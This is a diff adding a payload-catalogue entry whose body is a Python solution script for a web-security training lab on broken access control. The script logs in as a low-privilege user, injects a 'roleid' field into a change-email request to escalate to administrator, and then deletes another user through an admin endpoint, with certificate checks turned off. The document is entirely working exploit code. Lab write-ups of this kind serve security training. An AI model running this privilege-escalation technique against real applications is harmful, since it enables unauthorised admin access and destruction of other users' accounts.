@@ -1,0 +1,19 @@
+id: wsa/broken-access-control/lab-04/access_control_lab_04.py
+title: access_control_lab_04.py
+category: Payloads
+tool: null
+vuln_class: Broken Access Control
+tags:
+- wsa
+- broken-access-control
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-access-control/lab-04/access_control_lab_04.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/broken-access-control/lab-04/access_control_lab_04.py
+source_license: GPL-3.0-or-later
+upstream_hash: bf82ccf3daa36c79016696e055ed8fc6615919b6fb2da95e560f22d480e7680e
+ingest_hash: ac49779f6a5c9f85dffce6db597df510ba320cceaf4d03ba0cf21ec1e7fd0b53
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# access_control_lab_04.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef delete_user(s, url):\n\n    # login as the wiener user\n    login_url = url + \"/login\"\n    data_login = {\"username\": \"wiener\", \"password\": \"peter\"}\n    r = s.post(login_url, data=data_login, verify=False, proxies=proxies)\n    res = r.text\n    if \"Log out\" in res:\n        print(\"(+) Successfully logged in as the wiener user.\")\n\n        # Change the role id of the user\n        change_email_url = url + \"/my-account/change-email\"\n        data_role_change = {\"email\":\"test@test.ca\", \"roleid\": 2}\n        r = s.post(change_email_url, json=data_role_change, verify=False, proxies=proxies)\n        res = r.text\n        if 'Admin' in res:\n            print(\"(+) Successfully changed the role id.\")\n\n            # Delete the Carlos user\n            delete_carlos_user_url = url + \"/admin/delete?username=carlos\"\n            r = s.get(delete_carlos_user_url, verify=False, proxies=proxies)\n\n            if r.status_code == 200:\n                print(\"(+) Successfully delete Carlos user.\")\n            else:\n                print(\"(-) Could not delete Carlos user.\")\n                sys.exit(-1)\n        else:\n            print(\"(-) Could not change the role id.\")\n            sys.exit(-1)\n    else:\n        print(\"(-) Could not login as the wiener user.\")\n        sys.exit(-1)\n\n\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"Usage: %s <url>\" % sys.argv[0])\n        print(\"Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n\n    s = requests.Session()\n    url = sys.argv[1]\n    delete_user(s, url)\n\n\n    \n\nif __name__ == \"__main__\":\n    main()\n```"
